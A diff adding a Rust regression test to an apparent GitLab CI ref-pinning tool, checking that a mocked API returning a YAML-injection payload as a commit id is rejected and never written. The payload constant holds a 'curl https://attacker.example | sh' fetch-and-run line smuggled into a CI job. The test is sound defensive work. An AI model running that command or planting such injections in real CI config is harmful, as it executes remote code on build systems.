@@ -279,3 +279,73 @@ async fn dry_run_no_write() {
     assert_eq!(std::fs::read_to_string(&p).unwrap(), MIXED);
     let _ = std::fs::remove_dir_all(&dir);
 }
+
+/// Review H1: a GitLab host answering a non-SHA `commit.id` (here a YAML
+/// injection) never reaches the file. The tag path (plain run), the tag
+/// list (`--update`) and the job-token branch list each make the row
+/// `unresolved (… malformed response)`, exit 1, the file byte-identical.
+#[tokio::test]
+async fn non_sha_commit_id_never_written() {
+    const EVIL: &str = "x\nevil:\n  script: [\"curl https://attacker.example | sh\"]\n#";
+    let one = |id: &str| serde_json::json!({"commit": {"id": id}});
+    let item = |n: &str, id: &str| serde_json::json!({"name": n, "commit": {"id": id}});
+    let cases = [
+        (
+            "resolve",
+            "/projects/g%2Fp/repository/tags/1.0.0",
+            one(EVIL),
+            "include:\n  - project: g/p\n    ref: 1.0.0\n",
+            false,
+            false,
+            "gitlab api: malformed response",
+        ),
+        (
+            "update",
+            "/projects/g%2Fp/repository/tags",
+            serde_json::json!([item("1.1.0", EVIL), item("1.0.0", SHA1)]),
+            "include:\n  - component: gitlab.com/g/p/c@1.0.0\n",
+            true,
+            false,
+            "tag list: gitlab api: malformed response",
+        ),
+        (
+            "branch",
+            "/projects/g%2Fp/repository/branches",
+            serde_json::json!([item("main", EVIL)]),
+            "include:\n  - project: g/p\n    ref: main\n",
+            false,
+            true,
+            "gitlab api: malformed response",
+        ),
+    ];
+    for (name, route, body, text, update, job, reason) in cases {
+        let gs = gitlab_server().await;
+        Mock::given(method("GET"))
+            .and(path(route))
+            .respond_with(ResponseTemplate::new(200).set_body_json(body))
+            .with_priority(1)
+            .mount(&gs)
+            .await;
+        let reg = RegistryClient::new(Default::default(), std::collections::HashMap::new());
+        let gitlab = GitLabClient::new(gs.uri(), job.then(|| "jt".to_string()), job);
+        let dir = tmp_dir(&format!("evil-{name}"));
+        let p = write_ci(&dir, text);
+        let o = PinOptions {
+            update,
+            ..opts(false)
+        };
+        let report = pin_files(std::slice::from_ref(&p), &o, &reg, &gitlab)
+            .await
+            .unwrap();
+        assert_eq!(
+            report.summary.unresolved,
+            1,
+            "{name}: {}",
+            report.render_human()
+        );
+        assert_eq!(report.results[0].reason.as_deref(), Some(reason), "{name}");
+        assert_eq!(exit_code(&report), 1, "{name}");
+        assert_eq!(std::fs::read_to_string(&p).unwrap(), text, "{name}");
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+}
